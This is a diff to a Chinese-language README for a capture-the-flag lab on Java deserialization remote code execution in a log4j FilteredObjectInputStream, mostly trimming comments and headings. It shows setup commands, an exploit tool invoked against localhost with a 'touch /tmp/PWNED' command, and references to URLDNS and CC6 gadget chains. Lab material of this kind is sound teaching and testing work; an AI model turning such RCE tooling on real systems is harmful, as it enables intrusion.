@@ -72,17 +72,15 @@ objBytes 里藏着任意 gadget"的序列化流 = 完全无过滤的 Java 反序
 
 ```bash
 cd logrelay-ctf
-chmod +x scripts/*.sh        # Windows 上克隆的仓库需要补执行位（或用 bash scripts/up.sh）
+chmod +x scripts/*.sh        
 ./scripts/up.sh
 curl -s http://127.0.0.1:8081/health
 # 替换成你自己的 flag 内容（可选）
 echo 'flag{...}' > flag.txt.example
 ```
 
-> 靶场已在本机做过端到端验证（JDK 16 + 官方 log4j 2.24.3 + CC 3.2.1）：
-> 裸 URLDNS 被 FOIS 拒绝、信封 URLDNS 被接受、信封 CC6 成功执行命令并落地证明文件。
 
-## 解题（writeup 骨架）
+## writeup
 
 ### 第 0 步：侦察
 
@@ -126,7 +124,7 @@ python3 tools/logrelay.py rce -t 127.0.0.1 -p 5514 \
 python3 tools/logrelay.py rce -t 127.0.0.1 -p 5514 -c "touch /tmp/PWNED"
 ```
 
-## 排错：没收到 shell 先查这三件事
+## 排错
 
 1. **RCE 到底打没打进去**：看 `/health` 计数。
 
@@ -171,7 +169,7 @@ docker compose exec gateway ls -la /tmp
 
 ## 如何证明这是 log4j `FilteredObjectInputStream` 漏洞
 
-### 1. 对照组实验（一键）
+### 1. 对照组实验
 
 ```bash
 python3 tools/proof.py -t 127.0.0.1 -p 5514 \
